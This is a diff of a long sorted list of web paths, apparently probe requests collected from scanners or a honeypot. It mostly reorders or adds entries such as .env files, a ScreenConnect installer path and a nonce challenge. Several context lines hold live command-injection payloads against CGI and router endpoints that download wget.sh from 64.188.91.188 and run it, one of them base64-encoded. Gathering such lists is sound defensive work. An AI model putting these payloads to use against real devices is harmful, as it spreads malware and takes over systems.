@@ -53,9 +53,9 @@ test.php
 docker-compose.yaml
 html/.env
 secrets.json
+sitemap.xml
 api/.git/config
 api/mcp
-sitemap.xml
 storage/.env
 storage/logs/laravel.log
 *
@@ -1046,6 +1046,7 @@ Api/.env
 App_Themes/Default/Images/favicon.ico
 Archipel/.env
 Assignment4/.env
+Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
 CFIDE/componentutils/
 CHANGELOG.txt
 ClientApp/.env
@@ -2296,7 +2297,6 @@ BACKEND/.env
 BE/.env
 BackEnd/.env
 Be/.env
-Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
 CMSPages/Staging/SyncServer.asmx
 CORE/.env
 CodeGolf.Web/ClientApp/.env
@@ -3132,6 +3132,7 @@ main.pl
 main.shtml
 manage/env
 management
+mapi.a1net.online:443
 market/.env
 market/.env.bak
 market/.env.dev
@@ -4696,6 +4697,7 @@ cgi-bin/vitogate.cgi
 cgi-bin/webapi
 cgi/bin;/board.cgi?cmd=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}vacron;`
 cgi/networkDiag.cgi
+challenge?nonce=0ee326a234d2b30c6e24fc6d7f3fbc78
 challenge?nonce=926f4ab286ff7a9835f624936948a7dc
 chart/values.yaml
 charts/values.yaml?v=18e6211fa9d09365
@@ -5340,7 +5342,6 @@ manager?action=getlogcat&region=maintenance&tag=1&priority=D;cd%24%7BIFS%7D%2Ftm
 manager?action=getlogcat&tag=1&priority=D;cd%24%7BIFS%7D%2Ftmp%3Brm%24%7BIFS%7D-rf%24%7BIFS%7Dwget.sh%3Bwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox%24%7BIFS%7Dwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh%24%7BIFS%7Dwget.sh%24%7BIFS%7Dgxv2200%3B
 manager?action=starttraceroute&addr=||echo$IFS"Y2Qke0lGU30vdG1wO3JtJHtJRlN9LXJmJHtJRlN9d2dldC5zaDt3Z2V0JHtJRlN9aHR0cDovLzY0LjE4OC45MS4xODgvd2dldC5zaDtidXN5Ym94JHtJRlN9d2dldCR7SUZTfWh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7c2gke0lGU313Z2V0LnNoJHtJRlN9Z2FjMjUwMDs="|base64$IFS-d|sh
 manager_dev_ping_t
-mapi.a1net.online:443
 marketplace/.env
 master.zip
 mcp.json?v=18e6211cce06cc0b
